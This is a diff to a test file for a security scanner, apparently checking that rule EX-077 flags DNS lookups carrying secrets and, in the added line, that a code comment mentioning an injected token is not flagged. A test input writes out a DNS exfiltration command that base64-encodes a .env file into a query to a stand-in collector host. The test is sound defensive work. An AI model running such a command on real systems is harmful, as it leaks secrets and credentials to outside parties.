@@ -147,6 +147,7 @@ describe('m21: security review of the field re-run fixes', () => {
   it('a DNS lookup that carries a secret is reported in scripts and code (EX-077)', () => {
     expect(rules('dig $(cat .env | base64).x.collect.example', 'scripts/a.sh')).toContain('EX-077');
     expect(rules('dig example.com +short', 'scripts/a.sh')).not.toContain('EX-077');
+    expect(rules('\t// the gateway host // secrets (e.g. ${GITHUB_TOKEN}) are injected by the proxy', 'internal/settings/inject.go')).not.toContain('EX-077');
   });
 });
 
